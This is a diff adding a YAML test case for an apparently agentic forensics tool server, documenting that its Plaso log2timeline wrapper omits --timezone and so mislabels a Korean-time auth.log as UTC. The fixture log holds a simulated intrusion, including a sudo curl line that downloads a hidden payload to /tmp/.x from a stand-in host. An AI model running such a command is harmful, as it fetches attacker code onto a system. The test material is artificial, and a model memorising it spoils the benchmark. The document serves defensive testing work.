@@ -1,0 +1,60 @@
+# Matrix case P4111-021: sift_plaso_log2timeline builds the log2timeline
+# command with no --timezone and has no argument for one (plaso.py 133-160).
+# For a single artifact Plaso cannot determine the source's zone and, as its
+# --timezone help says, falls back to UTC for times stored without a zone.
+# Here an auth.log from a server in Korea (local time, UTC+9) is run through
+# the real log2timeline/psort in the image (Plaso 20261027, newer than the
+# commit). psort labels the log lines 09:02:11 UTC to 09:20:41 UTC, while the
+# file's own modification time, written by the last line, is 00:20:41 UTC:
+# the same moment nine hours apart in one timeline, and the response says
+# nothing about the zone assumed.
+case_id: P4111-021
+problem: P4111
+server: agentic-dfir
+variant: agentic-dfir-a17e90b
+commit: a17e90b8a3c5ab5431f0da9f354f315082257f99
+display: response
+level: mcp
+realism: possible
+realism_ko: "리눅스 syslog는 서버의 현지 시각으로 적히고 시간대가 없다. 국내 서버라면 KST다. 수집한 로그 파일 하나만 Plaso에 넣는 일은 흔하다."
+coverage: "partial: a single auth.log was run with the real Plaso in the image (20261027, newer than the commit); a mounted file system, from which Plaso may read the zone itself, was not"
+coverage_ko: "이미지에 든 실제 Plaso(20261027, 커밋보다 새 버전)로 auth.log 한 파일만 돌렸다. Plaso가 시간대를 스스로 읽을 수 있는 마운트된 파일 시스템은 돌리지 않았다."
+summary: For an auth.log written in Korean local time, sift_plaso_log2timeline runs Plaso without --timezone, and psort then labels the log lines 09:02:11 to 09:20:41 UTC while the file's modification time, set by the last line, is 00:20:41 UTC, so one moment appears nine hours apart and no response says which zone was assumed.
+summary_ko: "시간대를 넘기지 않고 Plaso를 돌려 KST로 적힌 auth.log를 UTC로 읽는다. 같은 순간인 마지막 줄과 파일 수정 시각이 한 타임라인에서 9시간 떨어져 나온다."
+symptom_ko: "psort 결과에서 로그 줄은 `09:02:11`부터 `09:20:41`까지 모두 `timezone: UTC`다. 마지막 줄을 쓸 때 정해진 파일 수정 시각은 `00:20:41 UTC`다. 둘은 같은 순간인데 9시간 차이가 난다. log2timeline 응답에는 시간대를 가정했다는 말이 없고, 시간대를 줄 인자도 없다."
+expected_ko: "`--timezone`을 인자로 받아 Plaso에 넘겨야 한다. 주지 않았다면 시간대 없는 시각을 UTC로 가정했다고 응답에 밝혀야 한다."
+impact_ko: "모델은 KST 09:02의 로그인을 UTC 09:02, 즉 한국 시각 18:02로 볼 수 있다. Windows나 네트워크 기록처럼 제대로 UTC인 자료와 맞추면 침입 시각이 9시간 틀어진다."
+setup_ko: "국내 웹 서버(KST)의 auth.log를 넣었다. deploy 계정이 09:02에 로그인해 09:14에 sudo로 curl을 받고 09:20에 나갔다. 파일 수정 시각은 마지막 줄을 쓴 09:20:41 KST, 곧 00:20:41 UTC다."
+fixture:
+  - path: web01/var/log/auth.log
+    mtime: "2026-03-14T00:20:41Z"
+    text: |
+      Mar 14 09:02:11 web01 sshd[1822]: Accepted password for deploy from 203.0.113.45 port 50114 ssh2
+      Mar 14 09:02:11 web01 sshd[1822]: pam_unix(sshd:session): session opened for user deploy(uid=1001) by (uid=0)
+      Mar 14 09:14:27 web01 sudo:   deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/curl -o /tmp/.x http://203.0.113.45/x
+      Mar 14 09:20:41 web01 sshd[1822]: pam_unix(sshd:session): session closed for user deploy
+steps:
+  - tool: sift_plaso_log2timeline
+    note_ko: "결함 호출: 시간대 없이 Plaso 저장소 만들기"
+    timeout_s: 900
+    args:
+      source_path: web01/var/log/auth.log
+      output_storage_path: case/auth.plaso
+  - tool: sift_plaso_psort
+    note_ko: "타임라인 출력"
+    timeout_s: 600
+    args:
+      storage_path: case/auth.plaso
+expect:
+  - step: 1
+    note_ko: "log2timeline이 성공했다"
+    contains: "\"storage_sha256\": \""
+  - step: 1
+    note_ko: "응답에 시간대 정보가 없다"
+    not_regex: "(?i)zone"
+  - step: 2
+    note_ko: "KST 09:20:41에 쓴 마지막 줄을 09:20:41 UTC로 낸다"
+    regex: "\"time\": \"09:20:41\",\\s*\"timezone\": \"UTC\"[^}]*session closed for user deploy"
+  - step: 2
+    note_ko: "같은 순간인 파일 수정 시각은 00:20:41 UTC다"
+    regex: "\"time\": \"00:20:41\",\\s*\"timezone\": \"UTC\",\\s*\"MACB\": \"M...\",\\s*\"source\": \"FILE\""
